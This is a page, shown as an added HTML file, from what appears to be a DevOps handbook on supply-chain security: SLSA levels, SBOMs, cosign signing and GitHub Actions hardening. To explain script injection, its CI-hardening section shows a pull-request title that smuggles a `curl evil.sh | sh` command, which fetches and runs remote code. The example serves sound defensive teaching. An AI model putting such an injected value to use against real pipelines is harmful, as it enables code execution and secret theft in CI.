@@ -1,0 +1,1074 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Supply-Chain Security - DevOps/SRE Reference</title>
+    <meta name="description" content="Secure the software supply chain: SLSA v1.2 levels, SBOMs, cosign keyless signing, SHA-pinned GitHub Actions, Kyverno and ValidatingAdmissionPolicy.">
+    <link rel="canonical" href="https://saurabh111121.github.io/devops-handbook/devops/supply-chain-security.html">
+    <link rel="icon" href="../favicon.svg" type="image/svg+xml">
+    <meta property="og:type" content="website">
+    <meta property="og:site_name" content="DevOps Handbook">
+    <meta property="og:title" content="Supply-Chain Security">
+    <meta property="og:description" content="Secure the software supply chain: SLSA v1.2 levels, SBOMs, cosign keyless signing, SHA-pinned GitHub Actions, Kyverno and ValidatingAdmissionPolicy.">
+    <meta property="og:url" content="https://saurabh111121.github.io/devops-handbook/devops/supply-chain-security.html">
+    <meta name="twitter:card" content="summary">
+    <link rel="stylesheet" href="../css/style.css">
+    <script src="../js/app.js"></script>
+</head>
+<body>
+
+    <!-- Top Navigation -->
+    <div id="topnav"></div>
+
+    <div class="container">
+
+        <nav class="breadcrumb" aria-label="Breadcrumb"><a href="../index.html">Home</a><span class="crumb-sep" aria-hidden="true">&rsaquo;</span><a href="index.html">DevOps</a><span class="crumb-sep" aria-hidden="true">&rsaquo;</span><span aria-current="page">Supply-Chain Security</span></nav>
+
+        <h1>Supply-Chain Security</h1>
+        <p class="subtitle">How to prove what is running in your cluster came from your source, through your build, unmodified: SLSA provenance, SBOMs, Sigstore signing, hardened CI and admission control, end to end.</p>
+        <p class="page-meta">Last reviewed: <time datetime="2026-12-21">December 2026</time> · Examples assume: Kubernetes 1.37 · cosign 3.1 · Kyverno 1.20 · Syft 1.58</p>
+
+        <!-- ============================================ -->
+        <!-- 1. Why it matters -->
+        <!-- ============================================ -->
+        <h2 id="why-it-matters">1. Why It Matters: The Threat Model</h2>
+
+        <p>Your software supply chain is every step and every party between a developer typing code and a container running in production. An attacker does not need to break your application if they can change what gets built, what gets pulled in, or what gets deployed. Each stage has its own attacks and its own control.</p>
+
+        <div class="diagram">
+            <div class="diagram-label">Where the supply chain is attacked, and what stops it</div>
+            <pre>
+  SOURCE              DEPENDENCIES          BUILD (CI)              ARTIFACT              DEPLOY
+ ┌────────┐          ┌────────────┐        ┌──────────────┐        ┌────────────┐        ┌────────────┐
+ │  Git   │─────────▶│ npm / PyPI │───────▶│ GitHub       │───────▶│ Registry   │───────▶│ Kubernetes │
+ │  repo  │          │ base images│        │ Actions      │        │ (GHCR)     │        │ admission  │
+ └────────┘          └────────────┘        └──────────────┘        └────────────┘        └────────────┘
+     ▲                    ▲                       ▲                      ▲                     ▲
+ bad commit /        typosquat /            compromised Action,    image swapped /        unsigned or
+ stolen token        dependency             stolen secrets,        tag re-pointed         unknown image
+                     confusion              tampered build                                deployed
+     │                    │                       │                      │                     │
+ branch rules,       lockfiles + hashes,    SHA pins, least         sign by digest,        verify signature
+ CODEOWNERS,         registry proxy,        privilege, OIDC,        SBOM + provenance      + identity before
+ signed commits      dependency review      SLSA provenance         attestations           admitting the Pod
+            </pre>
+        </div>
+
+        <table>
+            <thead>
+                <tr><th>Attack</th><th>How it works</th><th>Primary control</th></tr>
+            </thead>
+            <tbody>
+                <tr><td><strong>Dependency confusion</strong></td><td>Attacker publishes a public package with the same name as your internal one and a higher version; a resolver that checks both registries picks the public one.</td><td>One registry proxy as the only index, scoped names (<code>@acme/</code>), lockfiles</td></tr>
+                <tr><td><strong>Typosquatting</strong></td><td>A package named <code>reqeusts</code> or <code>lodahs</code> waits for a typo, then runs an install script.</td><td>Dependency review on PRs, allow-lists, Scorecard and reputation checks</td></tr>
+                <tr><td><strong>Compromised CI</strong></td><td>A third-party Action, runner image or stolen token runs attacker code inside your pipeline with your secrets.</td><td>SHA pinning, least-privilege <code>permissions:</code>, OIDC instead of stored keys, egress control</td></tr>
+                <tr><td><strong>Tampered build</strong></td><td>Build steps or the build platform inject code that is not in the source repository.</td><td>SLSA Build L3 (isolated, hosted builder that signs provenance)</td></tr>
+                <tr><td><strong>Malicious image</strong></td><td>A tag is re-pointed, or someone pushes a look-alike image, and the cluster runs it.</td><td>Deploy by digest, sign with cosign, verify at admission</td></tr>
+            </tbody>
+        </table>
+
+        <h3 id="incidents-worth-knowing">Incidents worth knowing</h3>
+
+        <div class="card card-danger">
+            <h4>March 2026: trivy-action / Trivy compromise</h4>
+            <p>A continuation of an attack first disclosed on 1 March 2026. Credential rotation was not atomic, so the attacker kept access and on <strong>19 March 2026</strong> force-pushed <strong>76 of 77</strong> version tags of <code>aquasecurity/trivy-action</code> and all 7 tags of <code>aquasecurity/setup-trivy</code> to malicious commits, and released a malicious Trivy <code>v0.69.4</code> binary and image. The injected step ran before the real scan, dumped the <code>Runner.Worker</code> process memory and swept the runner for cloud, SSH and Kubernetes credentials, then exfiltrated them. Docker Hub images <code>0.69.5</code> and <code>0.69.6</code> were pushed separately with stolen Docker Hub credentials on 22 March.</p>
+            <p><strong>Who was safe:</strong> workflows pinned to a full commit SHA of a known-good commit, images referenced by digest, and trivy-action <code>0.35.0</code>, which was protected by GitHub immutable releases. Tags were mutable; SHAs were not. The advisory's first remediation after "rotate everything" was "pin GitHub Actions to full, immutable commit SHA hashes".</p>
+        </div>
+
+        <div class="card card-warning">
+            <h4>March 2025: tj-actions/changed-files (<a href="https://github.com/advisories/GHSA-mrrh-fwg8-r2c3">CVE-2025-30066</a>)</h4>
+            <p>On 14 to 15 March 2025 attackers retroactively re-pointed multiple version tags to one malicious commit. The payload dumped secrets from the runner's memory and printed them, encoded, into build logs, which anyone can read for public repositories. More than 23,000 repositories used the Action. Again: tags moved, SHA pins to a good commit did not.</p>
+        </div>
+
+        <div class="card card-warning">
+            <h4>March 2024: xz-utils backdoor (<a href="https://nvd.nist.gov/vuln/detail/CVE-2024-3094">CVE-2024-3094</a>)</h4>
+            <p>Malicious code shipped in the upstream release tarballs of xz <code>5.6.0</code> and <code>5.6.1</code>. The obfuscated payload was committed as binary test files, but the build step that extracted it and modified <code>liblzma</code> existed <em>only in the tarballs</em>, not in Git. OpenSSH does not use liblzma directly, but Debian and several other distributions patch it for systemd notification, and libsystemd depends on liblzma: the result was a pre-authentication backdoor in <code>sshd</code>. That gap between "source" and "released artifact" is exactly what provenance and reproducible builds are meant to close.</p>
+        </div>
+
+        <!-- ============================================ -->
+        <!-- 2. SLSA -->
+        <!-- ============================================ -->
+        <h2 id="slsa">2. SLSA v1.2: Levels and Provenance</h2>
+
+        <p><strong>SLSA</strong> (Supply-chain Levels for Software Artifacts, said "salsa") is an OpenSSF framework of incremental levels. Version 1.0 kept only the <strong>Build track</strong>; <strong>v1.2</strong> adds a <strong>Source track</strong> and restructures the spec around multiple tracks. Levels are per track: "SLSA Build L3" says nothing about source controls.</p>
+
+        <h3 id="build-track">Build track</h3>
+        <table>
+            <thead>
+                <tr><th>Level</th><th>Name</th><th>What the build platform must guarantee</th><th>Protects against</th></tr>
+            </thead>
+            <tbody>
+                <tr><td><strong>L0</strong></td><td>No guarantees</td><td>Nothing</td><td>Nothing</td></tr>
+                <tr><td><strong>L1</strong></td><td>Provenance exists</td><td>Automatically generates provenance: who built it, with what process, from what top-level inputs. May be unsigned or incomplete.</td><td>Mistakes (building from a commit not in the repo); helps inventory and debugging. Trivial to forge.</td></tr>
+                <tr><td><strong>L2</strong></td><td>Hosted build platform</td><td>Builds run on a hosted platform that <strong>generates and signs</strong> the provenance itself. Consumers validate the signature.</td><td>Tampering after the build; limits builds to auditable platforms.</td></tr>
+                <tr><td><strong>L3</strong></td><td>Hardened builds</td><td>Runs cannot influence one another, even in the same project, and the signing secret is <strong>not reachable from user-defined build steps</strong>.</td><td>Tampering during the build by insiders, stolen credentials or other tenants.</td></tr>
+            </tbody>
+        </table>
+
+        <h3 id="source-track-new-in-v1-2">Source track (new in v1.2)</h3>
+        <table>
+            <thead>
+                <tr><th>Level</th><th>Name</th><th>Requirement</th></tr>
+            </thead>
+            <tbody>
+                <tr><td><strong>L1</strong></td><td>Version controlled</td><td>Source lives in a modern version control system.</td></tr>
+                <tr><td><strong>L2</strong></td><td>History &amp; Provenance</td><td>Branch history is continuous, immutable and retained; the source control system issues source provenance attestations for each new revision.</td></tr>
+                <tr><td><strong>L3</strong></td><td>Continuous technical controls</td><td>The source control system enforces the organization's technical controls (for example required checks) on named references such as <code>main</code>.</td></tr>
+                <tr><td><strong>L4</strong></td><td>Two-party review</td><td>Two trusted persons review every change to protected branches.</td></tr>
+            </tbody>
+        </table>
+
+        <h3 id="what-provenance-is">What provenance is</h3>
+        <p>Provenance is a signed statement, in <a href="https://in-toto.io/">in-toto</a> format, that says "this artifact digest was produced by this builder, from this source revision, with these parameters". The SLSA predicate type is <code>https://slsa.dev/provenance/v1</code>.</p>
+
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">provenance.json (trimmed)</span>
+                <span class="tag tag-blue">JSON</span>
+            </div>
+            <pre><code>{
+  "_type": "https://in-toto.io/Statement/v1",
+  "subject": [{ "name": "ghcr.io/acme/web", "digest": { "sha256": "9f2c..." } }],
+  "predicateType": "https://slsa.dev/provenance/v1",
+  "predicate": {
+    "buildDefinition": {
+      "buildType": "https://actions.github.io/buildtypes/workflow/v1",
+      "externalParameters": { "workflow": { "ref": "refs/heads/main", "repository": "https://github.com/acme/web", "path": ".github/workflows/release.yml" } },
+      "resolvedDependencies": [{ "uri": "git+https://github.com/acme/web@refs/heads/main", "digest": { "gitCommit": "4b1e..." } }]
+    },
+    "runDetails": {
+      "builder": { "id": "https://github.com/actions/runner/github-hosted" },
+      "metadata": { "invocationId": "https://github.com/acme/web/actions/runs/123/attempts/1" }
+    }
+  }
+}</code></pre>
+        </div>
+
+        <h3 id="how-common-tools-map-to-levels">How common tools map to levels</h3>
+        <table>
+            <thead>
+                <tr><th>Tool</th><th>Level</th><th>Why</th></tr>
+            </thead>
+            <tbody>
+                <tr><td>BuildKit <code>--provenance=mode=max</code> on its own</td><td>Build L1</td><td>Provenance exists, but it is generated inside steps you control and is not signed by the platform.</td></tr>
+                <tr><td>GitHub artifact attestations (<code>actions/attest</code>, <code>actions/attest-build-provenance</code>)</td><td>Build L2</td><td>GitHub's hosted runner obtains a Sigstore certificate bound to the workflow and signs the provenance. GitHub's docs state attestations alone give Build L2.</td></tr>
+                <tr><td>Artifact attestations inside a shared <strong>reusable workflow</strong></td><td>Build L3</td><td>The reusable workflow isolates the build and signing from the calling workflow; the certificate names the reusable workflow, so consumers can require it.</td></tr>
+                <tr><td><code>slsa-framework/slsa-github-generator</code> (last release v2.1.0)</td><td>Build L3</td><td>Isolated reusable workflows generate and sign provenance where your build steps cannot reach the key. <strong>The project is archived as of December 2026</strong>: its README now recommends GitHub artifact attestations, <code>slsa-framework/actions</code> for L3 provenance, and <code>slsa-framework/verifier</code> or <code>gh attestation verify</code> to verify. Keep existing pipelines verifiable, but do not start new ones on it.</td></tr>
+            </tbody>
+        </table>
+
+        <div class="card card-info">
+            <h4>Interview framing</h4>
+            <p>L1 answers "do we know how this was built?", L2 answers "can we trust that record was not edited after the build?", L3 answers "could the build itself have been tampered with from inside?". Most teams on GitHub-hosted runners reach L2 in an afternoon and L3 by moving the build into one reusable workflow the whole organization calls.</p>
+        </div>
+
+        <!-- ============================================ -->
+        <!-- 3. SBOMs -->
+        <!-- ============================================ -->
+        <h2 id="sboms">3. SBOMs: What Is Inside the Artifact</h2>
+
+        <p>An <strong>SBOM</strong> (software bill of materials) is the ingredient list of an artifact: every OS package and library, with versions, licenses and identifiers such as <code>pkg:npm/lodash@4.17.21</code> (a package URL, or purl). Provenance says <em>how</em> something was built; an SBOM says <em>what</em> is in it. When the next xz or log4j lands, the SBOMs you stored tell you in minutes which images contain it.</p>
+
+        <table>
+            <thead>
+                <tr><th></th><th>SPDX</th><th>CycloneDX</th></tr>
+            </thead>
+            <tbody>
+                <tr><td>Steward</td><td>Linux Foundation; ISO/IEC 5962</td><td>OWASP; ECMA-424</td></tr>
+                <tr><td>Origin and strength</td><td>License compliance; rich relationships between packages and files</td><td>Security; native fields for vulnerabilities, VEX and services</td></tr>
+                <tr><td>Common JSON flavour</td><td><code>spdx-json</code> (SPDX 2.3)</td><td><code>cyclonedx-json</code></td></tr>
+                <tr><td>cosign <code>--type</code></td><td><code>spdxjson</code></td><td><code>cyclonedx</code></td></tr>
+            </tbody>
+        </table>
+        <p>Both are accepted by Syft, Grype, Trivy, GitHub and most registries. Pick one per organization so your search tooling only has to parse one format.</p>
+
+        <h3 id="generate">Generate</h3>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">generate-sbom.sh</span>
+                <span class="tag tag-green">Shell</span>
+            </div>
+            <pre><code># Syft 1.58: scan an image by digest, write two formats in one pass
+syft ghcr.io/acme/web@sha256:9f2c... \
+  -o spdx-json=sbom.spdx.json \
+  -o cyclonedx-json=sbom.cdx.json
+
+# Syft on a source directory (lockfiles, manifests)
+syft dir:. -o cyclonedx-json=src.cdx.json
+
+# BuildKit: attach an SBOM and max-detail provenance to the image itself
+docker buildx build \
+  --sbom=true \
+  --provenance=mode=max \
+  -t ghcr.io/acme/web:1.4.0 --push .
+
+# Read back what BuildKit attached
+docker buildx imagetools inspect ghcr.io/acme/web:1.4.0 --format '{{ json .SBOM }}'
+docker buildx imagetools inspect ghcr.io/acme/web:1.4.0 --format '{{ json .Provenance }}'</code></pre>
+        </div>
+        <p>BuildKit stores these as attestation manifests inside the image index, so the pushed reference becomes a multi-manifest index even for one platform. <code>mode=max</code> records build arguments and full step detail; it can expose secrets passed as build args, so pass secrets with <code>--secret</code>, never <code>--build-arg</code>.</p>
+
+        <h3 id="scan">Scan</h3>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">scan.sh</span>
+                <span class="tag tag-green">Shell</span>
+            </div>
+            <pre><code># Grype reads the SBOM, so no image pull is needed
+grype sbom:./sbom.spdx.json --fail-on critical
+
+# Trivy can scan an SBOM or the image directly
+trivy sbom sbom.cdx.json --severity HIGH,CRITICAL
+trivy image --severity CRITICAL --exit-code 1 --ignore-unfixed ghcr.io/acme/web@sha256:9f2c...</code></pre>
+        </div>
+
+        <h3 id="vex-in-brief">VEX in brief</h3>
+        <p><strong>VEX</strong> (Vulnerability Exploitability eXchange) is a signed statement that a known CVE does or does not affect a product, with a justification such as <code>vulnerable_code_not_in_execute_path</code>. It is how you stop a scanner from failing every build on a CVE that cannot be reached, without hiding it. Formats: OpenVEX, CycloneDX VEX and CSAF.</p>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">vex.sh</span>
+                <span class="tag tag-green">Shell</span>
+            </div>
+            <pre><code>vexctl create --product="pkg:oci/web?repository_url=ghcr.io/acme/web" \
+  --vuln="CVE-2026-12345" --status="not_affected" \
+  --justification="vulnerable_code_not_in_execute_path" &gt; web.openvex.json
+
+trivy image --vex web.openvex.json ghcr.io/acme/web@sha256:9f2c...
+grype ghcr.io/acme/web@sha256:9f2c... --vex web.openvex.json</code></pre>
+        </div>
+
+        <h3 id="store-sboms-as-attestations">Store SBOMs as attestations</h3>
+        <p>An SBOM in a build artifact folder gets lost and cannot be trusted. Attach it to the image digest as a signed in-toto attestation, so anyone can fetch it later and prove which build produced it:</p>
+        <pre><code>cosign attest --yes --type spdxjson --predicate sbom.spdx.json ghcr.io/acme/web@sha256:9f2c...</code></pre>
+        <p>On GitHub you can instead use <code>actions/attest</code> with <code>sbom-path</code>, which stores the attestation in GitHub's attestation API and, with <code>push-to-registry: true</code>, in the registry.</p>
+
+        <!-- ============================================ -->
+        <!-- 4. Sigstore -->
+        <!-- ============================================ -->
+        <h2 id="sigstore">4. Signing with Sigstore and cosign</h2>
+
+        <p><strong>Sigstore</strong> is free public infrastructure for signing software without managing long-lived keys. <strong>cosign</strong> is its CLI for containers and blobs. Keyless signing replaces "who holds the private key?" with "which identity signed, and was that recorded publicly?".</p>
+
+        <div class="diagram">
+            <div class="diagram-label">Keyless signing: what happens inside "cosign sign"</div>
+            <pre>
+ CI job (GitHub Actions)                    Sigstore public-good instance
+ ───────────────────────                    ─────────────────────────────
+ 1. request OIDC token  ──────────────────▶ token.actions.githubusercontent.com
+    (needs id-token: write)                  issues a JWT naming repo, workflow, ref
+
+ 2. make ephemeral key pair (in memory)
+
+ 3. send token + public key  ─────────────▶ Fulcio (certificate authority)
+                                             checks the token, issues a ~10-minute
+                             ◀───────────── X.509 cert whose SAN = workflow identity
+
+ 4. sign the image digest with the
+    ephemeral key, then discard the key
+
+ 5. record signature + cert  ─────────────▶ Rekor (transparency log)
+                             ◀───────────── signed inclusion proof / timestamp
+
+ 6. push a Sigstore bundle to the registry, attached to the digest
+    (OCI 1.1 referrer by default in cosign 3)
+
+ Verifier: "Was this digest signed by a Fulcio cert whose identity is
+ https://github.com/acme/web/.github/workflows/release.yml@refs/heads/main,
+ issued for https://token.actions.githubusercontent.com, and logged in Rekor
+ while the cert was valid?"
+            </pre>
+        </div>
+
+        <p>The certificate expires in minutes, but that is fine: Rekor's timestamp proves the signature was made while the certificate was valid. The trust roots for Fulcio and Rekor are distributed through Sigstore's TUF repository.</p>
+
+        <h3 id="what-changed-in-cosign-3">What changed in cosign 3</h3>
+        <div class="card card-warning">
+            <ul>
+                <li><strong>Bundle format is the default.</strong> cosign 3.0 turned on by default the standardized protobuf <strong>Sigstore bundle</strong> (signature, certificate and log proof in one object) that cosign 2.6 offered behind <code>--new-bundle-format</code>. You no longer pass that flag.</li>
+                <li><strong>OCI 1.1 referrers.</strong> Container signatures and attestations are stored as OCI 1.1 referring artifacts, not the old <code>sha256-&lt;digest&gt;.sig</code> tags. Tools that only look for <code>.sig</code> tags miss them; old signatures still verify.</li>
+                <li><strong>Signing config from TUF.</strong> Service URLs (Fulcio, Rekor, timestamp authority) come from Sigstore's signing config by default; <code>--trusted-root</code> and <code>--signing-config</code> take one file each for private deployments. <code>--use-signing-config</code> was deprecated in 3.1.</li>
+                <li><strong>Rekor v2.</strong> cosign 3.1 can log to Rekor v2; DSSE attestations are logged as hashed entries, which unblocks large SBOM attestations.</li>
+                <li><strong>Deprecations heading for cosign 4:</strong> several legacy verification-material flags, <code>--payload</code>, <code>--output-attestation</code> and some subcommands. You may still use them in 3.x; do not build new scripts on them.</li>
+            </ul>
+        </div>
+
+        <h3 id="sign-and-verify-keyless">Sign and verify (keyless)</h3>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">sign-and-verify.sh</span>
+                <span class="tag tag-green">Shell</span>
+            </div>
+            <pre><code># Always sign the DIGEST. A tag can be re-pointed after you sign it.
+DIGEST=$(docker buildx imagetools inspect ghcr.io/acme/web:1.4.0 --format '{{ .Manifest.Digest }}')
+cosign sign --yes ghcr.io/acme/web@${DIGEST}      # --yes skips the interactive upload prompt in CI
+
+# Verify: identity AND issuer, both exact
+cosign verify ghcr.io/acme/web@${DIGEST} \
+  --certificate-identity 'https://github.com/acme/web/.github/workflows/release.yml@refs/heads/main' \
+  --certificate-oidc-issuer 'https://token.actions.githubusercontent.com'
+
+# Allow release tags too, with an anchored regular expression
+cosign verify ghcr.io/acme/web@${DIGEST} \
+  --certificate-identity-regexp '^https://github\.com/acme/web/\.github/workflows/release\.yml@refs/(heads/main|tags/v.*)$' \
+  --certificate-oidc-issuer 'https://token.actions.githubusercontent.com'</code></pre>
+        </div>
+        <div class="card card-danger">
+            <p><strong>Never verify with a wildcard identity in production</strong> (<code>--certificate-identity-regexp '.*'</code>). Anyone can get a Fulcio certificate for <em>their own</em> GitHub workflow; the signature only means something when you pin <em>whose</em> it is. An unanchored regex such as <code>github.com/acme/</code> also matches <code>github.com/acme-evil/</code>.</p>
+        </div>
+
+        <h3 id="key-based-signing-with-a-cloud-kms">Key-based signing with a cloud KMS</h3>
+        <p>Use a key when you cannot use public Sigstore (air-gapped clusters, regulatory rules) or want one stable organizational key. The private key never leaves the KMS.</p>
+        <pre><code>cosign generate-key-pair --kms awskms:///alias/cosign-release      # creates the key in AWS KMS
+cosign sign --yes --key awskms:///alias/cosign-release ghcr.io/acme/web@${DIGEST}
+cosign verify --key awskms:///alias/cosign-release ghcr.io/acme/web@${DIGEST}
+# also: gcpkms://projects/P/locations/L/keyRings/R/cryptoKeys/K, azurekms://VAULT.vault.azure.net/KEY, hashivault://KEY</code></pre>
+        <p>Trade-off: you now own key rotation, access policy and revocation. Keyless gives you per-build identity in the certificate; a KMS key only tells you "someone with sign permission on this key".</p>
+
+        <h3 id="attestations">Attestations</h3>
+        <pre><code># Attach a signed in-toto attestation (SBOM, vuln scan, custom predicate)
+cosign attest --yes --type spdxjson   --predicate sbom.spdx.json ghcr.io/acme/web@${DIGEST}
+cosign attest --yes --type cyclonedx  --predicate sbom.cdx.json  ghcr.io/acme/web@${DIGEST}
+
+# Verify and extract the SBOM
+cosign verify-attestation --type spdxjson \
+  --certificate-identity-regexp '^https://github\.com/acme/web/\.github/workflows/release\.yml@refs/(heads/main|tags/v.*)$' \
+  --certificate-oidc-issuer https://token.actions.githubusercontent.com \
+  ghcr.io/acme/web@${DIGEST} | jq -r '.payload' | base64 -d | jq '.predicate'</code></pre>
+
+        <!-- ============================================ -->
+        <!-- 5. Hardening CI -->
+        <!-- ============================================ -->
+        <h2 id="hardening-ci">5. Hardening CI (GitHub Actions)</h2>
+
+        <p>The CI runner holds the most valuable secrets in the company and runs third-party code on every push. Treat it as production. For pipeline design in general see <a href="cicd.html">CI/CD &amp; Pipelines</a>; for where the secrets themselves should live see <a href="secrets-management.html">Secrets Management</a>.</p>
+
+        <h3 id="pin-every-action-to-a-full-commit-sha">Pin every Action to a full commit SHA</h3>
+        <p>A tag (<code>@v4</code>, even <code>@v4.2.1</code>) is a movable pointer. Whoever controls the Action's repository can move it, which is exactly what happened to trivy-action and tj-actions. A 40-character commit SHA cannot be changed. Keep the version in a comment so humans and Dependabot can read it.</p>
+        <pre><code># Bad: mutable
+- uses: aquasecurity/trivy-action@v0.36.0
+# Good: immutable, readable, Dependabot-updatable
+- uses: aquasecurity/trivy-action@ed142fd0673e97e23eac54620cfb913e5ce36c25 # v0.36.0</code></pre>
+        <p>Pinning protects you from tag re-pointing, not from a malicious commit you pinned to. Pair it with review of update PRs and a short cooldown before adopting new releases. Composite Actions can still pull unpinned Actions or download tools internally; harden-runner's egress policy (below) is the backstop for that.</p>
+
+        <h3 id="least-privilege-permissions">Least-privilege <code>permissions:</code></h3>
+        <pre><code>permissions: {}              # workflow default: the GITHUB_TOKEN can do nothing
+
+jobs:
+  test:
+    permissions:
+      contents: read         # checkout only
+  release:
+    permissions:
+      contents: read
+      packages: write        # push to GHCR
+      id-token: write        # mint OIDC token (cloud login, Sigstore)
+      attestations: write    # store artifact attestations</code></pre>
+        <p>Also set the repository or organization default token permission to read-only, and pass <code>persist-credentials: false</code> to <code>actions/checkout</code> so later steps cannot reuse the token stored in <code>.git/config</code>.</p>
+
+        <h3 id="oidc-federation-no-long-lived-cloud-keys">OIDC federation: no long-lived cloud keys</h3>
+        <p>Instead of storing <code>AWS_SECRET_ACCESS_KEY</code> as a secret, the job asks GitHub for a short-lived OIDC token and exchanges it for temporary cloud credentials. The security lives in the cloud trust policy: it must check <strong>which repository, branch or environment</strong> is asking.</p>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">AWS IAM role trust policy</span>
+                <span class="tag tag-blue">JSON</span>
+            </div>
+            <pre><code>{
+  "Version": "2012-10-17",
+  "Statement": [{
+    "Effect": "Allow",
+    "Principal": { "Federated": "arn:aws:iam::111122223333:oidc-provider/token.actions.githubusercontent.com" },
+    "Action": "sts:AssumeRoleWithWebIdentity",
+    "Condition": {
+      "StringEquals": {
+        "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+        "token.actions.githubusercontent.com:sub": "repo:acme/web:environment:production"
+      }
+    }
+  }]
+}</code></pre>
+        </div>
+        <pre><code>- uses: aws-actions/configure-aws-credentials@789683517d297d8e6dae7a179e3ab5483a61a739 # v6.3.3
+  with:
+    role-to-assume: arn:aws:iam::111122223333:role/web-deploy
+    aws-region: eu-west-1</code></pre>
+        <table>
+            <thead>
+                <tr><th><code>sub</code> value</th><th>Who can assume the role</th></tr>
+            </thead>
+            <tbody>
+                <tr><td><code>repo:acme/web:environment:production</code></td><td>Only jobs in that repo that use the protected <code>production</code> environment (best for deploy roles)</td></tr>
+                <tr><td><code>repo:acme/web:ref:refs/heads/main</code></td><td>Only runs on <code>main</code> (jobs without an environment)</td></tr>
+                <tr><td><code>repo:acme/web:pull_request</code></td><td>Any <code>pull_request</code> run in the repo, whatever the branch: read-only roles at most</td></tr>
+                <tr><td><code>repo:acme/*</code> with <code>StringLike</code></td><td>Every repo and branch in the org: almost always too broad</td></tr>
+            </tbody>
+        </table>
+        <p>A missing <code>sub</code> condition is the classic mistake: it lets <em>any</em> GitHub repository in the world assume your role.</p>
+
+        <h3 id="pull-request-target-and-script-injection"><code>pull_request_target</code> and script injection</h3>
+        <div class="card card-danger">
+            <h4><code>pull_request_target</code></h4>
+            <p>It runs in the context of the <strong>base</strong> repository, with secrets and a write-capable token, even for PRs from forks. That is safe for labelling or commenting. It becomes remote code execution the moment the workflow checks out and runs the PR's code (<code>ref: ${{ github.event.pull_request.head.sha }}</code> followed by <code>npm install</code> or <code>make</code>). Use <code>pull_request</code> to build untrusted code (no secrets for forks), and if a privileged step must act on the result, pass artifacts to a separate <code>workflow_run</code> job that never executes them.</p>
+        </div>
+        <p><strong>Script injection</strong>: <code>${{ }}</code> expressions are pasted into the shell script <em>before</em> it runs. A PR titled <code>a"; curl evil.sh | sh; echo "</code> becomes code.</p>
+        <pre><code># Vulnerable
+- run: |
+    echo "Title: ${{ github.event.pull_request.title }}"
+
+# Safe: pass untrusted input through an environment variable
+- env:
+    TITLE: ${{ github.event.pull_request.title }}
+  run: |
+    echo "Title: $TITLE"</code></pre>
+        <p>Untrusted fields include PR titles and bodies, branch names, commit messages, issue and comment bodies, and <code>github.head_ref</code>. Linters such as <code>zizmor</code> and <code>actionlint</code> catch these patterns and unpinned Actions in CI.</p>
+
+        <h3 id="egress-control-with-harden-runner">Egress control with harden-runner</h3>
+        <p>Most CI malware exfiltrates over the network. StepSecurity's harden-runner watches outbound connections from the runner; run it in <code>audit</code> to learn the normal endpoints, then switch to <code>block</code> with an allow-list. Put it first in each job, and always set <code>egress-policy</code> explicitly (its default is <code>block</code>, which allows only the endpoints you list). The run's insights page has a Recommendations tab that generates the allow-list from past runs; the list below is an illustration for this page's workflow.</p>
+        <pre><code>- uses: step-security/harden-runner@2729a7c62761011636927c1fdd6ae297c79cf96c # v2.24.1
+  with:
+    egress-policy: block
+    allowed-endpoints: &gt;
+      github.com:443
+      api.github.com:443
+      ghcr.io:443
+      pkg-containers.githubusercontent.com:443
+      fulcio.sigstore.dev:443
+      rekor.sigstore.dev:443
+      tuf-repo-cdn.sigstore.dev:443</code></pre>
+        <p>The trivy-action payload sent data to a typosquatted domain; a block policy would have stopped the upload even with the malicious code running.</p>
+
+        <h3 id="dependabot-for-actions">Dependabot for Actions</h3>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">.github/dependabot.yml</span>
+                <span class="tag tag-blue">YAML</span>
+            </div>
+            <pre><code>version: 2
+updates:
+  - package-ecosystem: "github-actions"
+    directory: "/"                 # "/" means the workflows in .github/workflows/
+    schedule:
+      interval: "weekly"
+    cooldown:
+      default-days: 7              # let the community find a bad release before you adopt it
+    groups:
+      actions:
+        patterns: ["*"]
+  - package-ecosystem: "docker"
+    directory: "/"
+    schedule:
+      interval: "weekly"</code></pre>
+        </div>
+        <p>Dependabot understands <code>@&lt;sha&gt; # vX.Y.Z</code> pins and updates both the SHA and the comment, so SHA pinning does not mean frozen dependencies.</p>
+
+        <h3 id="protected-environments">Protected environments</h3>
+        <p>An <strong>environment</strong> (Settings, Environments) gates a job: required reviewers, a wait timer, and which branches or tags may deploy. Environment secrets are only released to jobs that pass the gate, and the OIDC <code>sub</code> becomes <code>repo:ORG/REPO:environment:NAME</code>, so the cloud role and the approval are tied together.</p>
+        <pre><code>jobs:
+  deploy:
+    environment: production        # waits for approval, only from allowed branches
+    permissions:
+      id-token: write
+      contents: read</code></pre>
+
+        <h3 id="build-provenance-with-github-artifact-attestations">Build provenance with GitHub artifact attestations</h3>
+        <p><code>actions/attest-build-provenance</code> signs SLSA provenance for an artifact with a Sigstore certificate tied to the workflow (Build L2). Since v4 it is a thin wrapper over <code>actions/attest</code>, which new workflows can use directly; both take the same subject inputs. Attestations are available on public repositories on all current plans and on private or internal repositories with GitHub Enterprise Cloud.</p>
+        <pre><code>permissions:
+  contents: read
+  packages: write
+  id-token: write
+  attestations: write
+  artifact-metadata: write          # storage record for the artifact (actions/attest v4)
+
+steps:
+  # ... build-push step with id: build ...
+  - uses: actions/attest-build-provenance@4d101475d8b20a2381f78447822ac1eab6504dd8 # v4.2.2
+    with:
+      subject-name: ghcr.io/acme/web
+      subject-digest: ${{ steps.build.outputs.digest }}
+      push-to-registry: true</code></pre>
+        <pre><code># Verify on a laptop or in a deploy job
+gh attestation verify oci://ghcr.io/acme/web@sha256:9f2c... -R acme/web
+
+# Require that a specific (reusable) workflow did the signing: the L3 check
+gh attestation verify oci://ghcr.io/acme/web@sha256:9f2c... -R acme/web \
+  --signer-workflow acme/platform/.github/workflows/build.yml
+
+# Verify an SBOM attestation and print the SBOM
+gh attestation verify oci://ghcr.io/acme/web@sha256:9f2c... -R acme/web \
+  --predicate-type https://spdx.dev/Document/v2.3 \
+  --format json --jq '.[].verificationResult.statement.predicate'</code></pre>
+
+        <!-- ============================================ -->
+        <!-- 6. Admission control -->
